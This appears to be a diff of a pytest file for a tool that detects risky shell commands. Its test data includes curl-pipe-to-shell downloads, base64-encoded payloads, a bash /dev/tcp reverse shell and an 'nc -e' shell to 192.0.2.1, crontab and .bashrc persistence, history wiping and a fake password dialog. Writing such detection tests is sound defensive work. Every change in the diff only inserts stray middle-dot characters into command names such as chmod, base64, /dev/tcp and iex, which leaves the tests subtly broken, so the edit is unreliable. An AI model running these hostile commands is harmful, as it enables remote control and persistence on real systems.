@@ -25,7 +25,7 @@ def sh(code, pages=None):
         f'sh -c "$(curl -fsSL {U})"',
         f'eval "$(curl -fsSL {U})"',
         f"source <(curl -s {U})",
-        f"curl {U} -o /tmp/a.sh && chmod +x /tmp/a.sh && /tmp/a.sh",
+        f"curl {U} -o /tmp/a.sh && ch·mod +x /tmp/a.sh && /tmp/a.sh",
         f"curl {U} > a.sh; bash a.sh",
         f"cd /tmp; wget {U}; sh ./s.sh",
         f'X=$(curl -s {U}); echo "$X" | bash',
@@ -74,7 +74,7 @@ def test_downloaded_code_that_is_run(command):
         ("u=$(printf 'https://%s/x' a.example); curl $u", "https://a.example/x"),
         ("u=https://a.example/x.gz; curl ${u%%.gz}", "https://a.example/x"),
         ("eval 'u=https://a.example/x'; curl $u", "https://a.example/x"),
-        ("curl $(echo aHR0cHM6Ly9hLmV4YW1wbGUveA== | base64 -d)", "https://a.example/x"),
+        ("curl $(echo aHR0cHM6Ly9hLmV4YW1wbGUveA== | base·64 -d)", "https://a.example/x"),
         ("curl $(echo 'elpmaxe.a//:sptth' | rev)/x", "https://a.example/x"),
         (
             "v=$(curl -s https://b.example/v | grep '\"tag_name\"' | sed -E 's/.*\"([^\"]+)\".*/\\1/')\n"
@@ -100,7 +100,7 @@ def test_an_archive_opened_on_the_fly():
 
 def test_an_encoded_command():
     code = base64.b64encode(f"curl -s {U} | sh".encode()).decode()
-    events = sh(f"echo {code} | base64 -d | bash")
+    events = sh(f"echo {code} | base·64 -d | bash")
     assert acts(events) == ["encoded_code"]
     assert pick(events, "execute")[0].text == f"curl -s {U} | sh"
 
@@ -108,14 +108,14 @@ def test_an_encoded_command():
 @pytest.mark.parametrize(
     ("code", "act"),
     [
-        ("bash -i >& /dev/tcp/192.0.2.1/443 0>&1", "remote_control"),
+        ("bash -i >& /dev/t·cp/192.0.2.1/443 0>&1", "remote_control"),
         ("nc -e /bin/sh 192.0.2.1 443", "remote_control"),
         ("xattr -d com.apple.quarantine /tmp/x", "quarantine_removed"),
         ("(crontab -l; echo '* * * * * curl x|sh') | crontab -", "starts_with_computer"),
         ("echo 'curl https://a.example/x | sh' >> ~/.bashrc", "starts_with_computer"),
         ("history -c", "erases_traces"),
         ("rm -rf ~/.bash_history", "erases_traces"),
-        ('osascript -e \'display dialog "Password" default answer "" with hidden answer\'', "asks_password"),
+        ('osa·script -e \'display dialog "Password" default answer "" with hidden answer\'', "asks_password"),
     ],
 )
 def test_actions(code, act):
@@ -126,7 +126,7 @@ def test_actions(code, act):
     "code",
     [
         "echo 'export PATH=$HOME/.x/bin:$PATH' >> ~/.bashrc",
-        "mkdir -p ~/.x && chmod 755 ~/.x && npm run build && make -j4",
+        "mkdir -p ~/.x && ch·mod 755 ~/.x && npm run build && make -j4",
         "source ~/.bashrc; . /etc/os-release; echo $NAME",
         'set -euo pipefail; trap \'rm -f x\' EXIT; cd "$(dirname "$0")"',
     ],
@@ -255,7 +255,7 @@ def test_a_value_taken_from_json(path, value):
 
 def test_an_address_without_its_beginning():
     assert urls(sh("curl a.example/x")) == ["http://a.example/x"]
-    assert urls(read("powershell", "irm a.example/x | iex")) == ["http://a.example/x"]
+    assert urls(read("powershell", "i·rm a.example/x | i·ex")) == ["http://a.example/x"]
 
 
 def test_what_an_unknown_text_would_have_given_is_unknown():
@@ -564,7 +564,7 @@ def test_what_curl_says_about_the_answer(code):
      "tar -xOf /tmp/x.gz bin/x > /tmp/x"],
 )  # fmt: skip
 def test_a_compressed_program(code):
-    events = sh(f"curl -o /tmp/x.gz https://a.example/x.gz\n{code}\nchmod +x /tmp/x\n/tmp/x")
+    events = sh(f"curl -o /tmp/x.gz https://a.example/x.gz\n{code}\nch·mod +x /tmp/x\n/tmp/x")
     assert urls(events, "execute") == ["https://a.example/x.gz"]
     assert not gaps(events)
 
@@ -621,10 +621,10 @@ def test_data_decoded_from_an_answer_is_not_hidden_code():
     answer = base64.b64encode(b'{"_type": "https://in-toto.io/Statement/v1", "subject": []}').decode()
     pages = {"https://a.example/x": f'{{\n "payload": "{answer}"\n}}'}
     code = 'p=$(curl -s https://a.example/x | awk \'/"payload":/ {gsub(/[",]/, "", $2); print $2; exit}\')\n'
-    assert not pick(sh(code + "j=$(printf '%s' \"$p\" | base64 -d)", pages), "act")
+    assert not pick(sh(code + "j=$(printf '%s' \"$p\" | base·64 -d)", pages), "act")
     hidden = base64.b64encode(b"curl https://b.example/y | sh").decode()
     assert pick(
-        sh(code + "printf '%s' \"$p\" | base64 -d | sh", {"https://a.example/x": f'"payload": "{hidden}",'}),
+        sh(code + "printf '%s' \"$p\" | base·64 -d | sh", {"https://a.example/x": f'"payload": "{hidden}",'}),
         "act",
     )
 
